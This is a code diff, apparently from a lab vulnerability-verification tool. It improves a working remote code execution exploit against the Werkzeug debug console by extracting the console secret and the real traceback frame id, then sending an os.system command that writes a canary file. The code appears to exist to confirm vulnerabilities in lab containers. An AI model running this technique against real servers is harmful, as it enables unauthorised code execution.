@@ -13513,6 +13513,7 @@ def verify_generic_werkzeug_debug_rce(
             _code_to_exec = f"import os; os.system('echo {_canary} > /tmp/wz_canary.txt')"
 
             _console_secret = None
+            _frame_id = "0"
             try:
                 r_exc_page = _rq.get(_exc_url, timeout=10)
                 _has_console = (r_exc_page.status_code in (200, 500) and
@@ -13527,6 +13528,19 @@ def verify_generic_werkzeug_debug_rce(
                     if _m_secret:
                         _console_secret = _m_secret.group(1)
                         step(f"[werkzeug-debug] console secret extraído: {_console_secret[:8]}…")
+                    # The `frm` parameter is NOT a small sequential index -- it's CPython's
+                    # id() of the actual traceback frame object (a large, essentially random
+                    # number), re-generated fresh on every exception, and the deepest/last
+                    # frame-* id in the page is the one the real console UI submits against.
+                    # A hardcoded "0" only works by coincidence (confirmed live: it happened to
+                    # work in isolated single-exception testing, then failed against
+                    # CVE-2024-34069's real target, which exposes BOTH /crash and /exception --
+                    # each hit registers its own new frame id, so "0" never matches once more
+                    # than one exception has fired against the process).
+                    _m_frame = _re_wz.findall(r'id="frame-(\d+)"', r_exc_page.text or "")
+                    if _m_frame:
+                        _frame_id = _m_frame[-1]
+                        step(f"[werkzeug-debug] frame id extraído: {_frame_id}")
             except Exception:
                 _has_console = False
 
@@ -13537,7 +13551,7 @@ def verify_generic_werkzeug_debug_rce(
                     r_exec = _rq.get(
                         _exc_url,
                         params={"__debugger__": "yes", "cmd": _code_to_exec,
-                                "frm": "0", "s": _console_secret},
+                                "frm": _frame_id, "s": _console_secret},
                         timeout=15,
                     )
                     _check = lab.exec_in_container("cat /tmp/wz_canary.txt 2>/dev/null")
@@ -13651,7 +13665,7 @@ def verify_generic_werkzeug_debug_rce(
                     r_exec2 = _pin_sess.get(
                         _exc_url,
                         params={"__debugger__": "yes", "cmd": _code_to_exec,
-                                "frm": "0", "s": _console_secret or ""},
+                                "frm": _frame_id, "s": _console_secret or ""},
                         timeout=15,
                     )
                     _check2 = lab.exec_in_container("cat /tmp/wz_canary.txt 2>/dev/null")
